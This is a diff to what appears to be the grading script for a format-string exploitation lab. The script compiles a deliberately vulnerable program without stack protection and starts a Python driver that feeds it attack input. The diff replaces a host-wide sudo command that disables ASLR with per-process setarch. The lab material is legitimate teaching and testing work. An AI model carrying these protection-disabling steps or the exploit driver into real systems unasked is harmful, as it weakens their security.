@@ -6,16 +6,30 @@
 # Emits FMT_SOLVED when the modify lands.
 cd "$HOME" || exit 2
 echo "[*] arch: $(uname -m)  user: $(id -un)"
-sudo sysctl -w kernel.randomize_va_space=0 >/dev/null 2>&1
+# ASLR is disabled for the vul_prog PROCESS ONLY (setarch -R, inside the driver);
+# this makes NO change to any host kernel setting (a lab must never touch the host).
 gcc -fno-stack-protector -g -o vul_prog vul_prog.c 2>/dev/null
 [ -x ./vul_prog ] || { echo "no vul_prog"; echo FMT_FAILED; exit 2; }
 
 cat > /tmp/fmt_drv.py <<'PY'
-import subprocess, struct, re, sys
+import subprocess, struct, re, sys, shutil, platform
 LRC=0
+# Disable ASLR for the vul_prog PROCESS only (ADDR_NO_RANDOMIZE) so the PIE load
+# base is stable across the discovery run and the attack run.  This touches NO
+# host kernel setting; the old 'sudo sysctl kernel.randomize_va_space' did, and a
+# lab must never change a host setting.
+PFX=[]
+if shutil.which('setarch'):
+    for _cand in (['setarch','-R'], ['setarch', platform.machine(), '-R']):
+        try:
+            if subprocess.run(_cand+['true'], stdout=subprocess.DEVNULL,
+                              stderr=subprocess.DEVNULL, timeout=5).returncode==0:
+                PFX=_cand; break
+        except Exception:
+            pass
 def run(payload, intval=b'1'):
     global LRC
-    p=subprocess.run(['./vul_prog'], input=intval+b'\n'+payload+b'\n',
+    p=subprocess.run(PFX+['./vul_prog'], input=intval+b'\n'+payload+b'\n',
                      stdout=subprocess.PIPE, stderr=subprocess.STDOUT, timeout=10)
     LRC=p.returncode
     return p.stdout.decode('latin1')
